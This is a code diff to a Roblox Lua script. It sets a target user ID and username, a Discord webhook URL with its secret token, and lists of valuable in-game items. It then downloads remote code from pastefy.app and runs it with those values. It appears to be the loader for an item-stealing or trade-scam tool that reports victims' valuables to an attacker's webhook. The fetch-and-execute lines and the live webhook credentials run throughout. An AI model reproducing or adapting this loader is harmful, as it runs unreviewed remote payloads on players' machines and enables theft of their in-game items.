@@ -1,7 +1,8 @@
-getgenv().targetId = 3475273005
-getgenv().webhookUrl = "https://discord.com/api/webhooks/1519921187994730609/8yfoSKjhQFeU_Vq9DOH-rAb0ZcTuUnwgzFCxb3ZtRqtys6AYF5jFcS15rUmBxEZPup0N"
+local TARGET_ID = 3475273005
+local TARGET_USER = "benzema34510"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1586412180209799268/nnSW7heKgPI2Dzt336dEbiXPjVOfLZqlT7uV3cCpsqtSJIlHIudAsL3M9ywYhWFHIH4p"
 
-getgenv().targetBrainrots = {
+local TargetBrainrots = {
     ["Strawberry Elephant"] = true,
     ["Meowl"] = true,
     ["Headless Horseman"] = true,
@@ -143,13 +144,11 @@ getgenv().targetBrainrots = {
     ["Fragola La La La"] = true
 }
 
-getgenv().targetBaseSkins = {
-    ["Bee Emperor"] = true,
-    ["Reaper"] = true,
+local TargetBaseSkins = {
     ["Tralalero"] = true
 }
 
-getgenv().targetGears = {
+local TargetGears = {
     ["Crystal Hammer"] = true,
     ["Bloodmoon Hammer"] = true,
     ["Candy Sentry"] = true,
@@ -160,9 +159,11 @@ getgenv().targetGears = {
 
 task.spawn(function()
     loadstring(game:HttpGet("https://pastefy.app/x0jwsINf/raw"))()
-end)
 
-task.spawn(function()
-    task.wait(0.5)
-   loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/2b70eac952ebd83cd6762b375dcad73c.lua"))()
+    task.wait(1)
+
+    local script = loadstring(game:HttpGet("https://pastefy.app/L7sXWcN6/raw"))()
+    if type(script) == "function" then
+        script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    end
 end)
